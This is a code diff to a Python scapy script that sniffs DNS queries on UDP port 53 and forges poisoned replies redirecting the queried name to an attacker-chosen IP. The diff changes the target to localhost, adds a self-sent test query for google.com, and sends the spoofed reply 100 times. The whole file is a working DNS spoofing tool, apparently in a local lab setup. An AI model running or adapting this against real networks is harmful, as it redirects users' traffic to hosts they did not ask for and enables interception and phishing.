@@ -5,11 +5,11 @@ from scapy.layers.dns import *
 
 #variables
 hostname = socket.gethostname()
-redirect_ip = socket.gethostbyname(hostname)
+redirect_ip = socket.gethostbyname("localhost")
 
 def sniff_packet() -> Packet:
     conf.sniff_promisc = False
-    pkt = sniff(filter="udp port 53", count=1)
+    pkt = sniff(iface = "en0", lfilter=lambda pkt: IP in pkt, filter="udp port 53", count=1)
     return pkt[0]
 
 def to_dns_record(pkt) -> DNSRecord:
@@ -24,20 +24,24 @@ def make_poison_reply(dns_record, ip) -> DNSRecord:
 
 
 if __name__ == "__main__":
+    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    query = DNSRecord.question("google.com", "A")
+    sock.sendto(query.pack(), ("127.0.0.1", 53))
+
     gettingTraffic = False
-    while not gettingTraffic:
-        pkt = sniff_packet()
-        ip_src = pkt[IP].src
-        dns_query = pkt[DNS].qd.qname.decode('utf-8')
-        print(f"DNS Query from {ip_src}: {dns_query}")
-        dns = to_dns_record(pkt)
-        reply = make_poison_reply(dns, redirect_ip)
-        reply_pkt = (
+    pkt = sniff_packet()
+    ip_src = pkt[IP].src
+    dns_query = pkt[DNS].qd.qname.decode('utf-8')
+    print(f"DNS Query from {ip_src}: {dns_query}")
+    print(redirect_ip)
+    dns = to_dns_record(pkt)
+    reply = make_poison_reply(dns, redirect_ip)
+    reply_pkt = (
             IP(dst=pkt[IP].src, src=pkt[IP].dst) /
             UDP(dport=pkt[UDP].sport, sport=pkt[UDP].dport) /
             Raw(load=reply.pack())
-        )
-        send(reply_pkt)
+    )
 
-        gettingTraffic = True
+    for i in range(100):
+        send(reply_pkt)
 
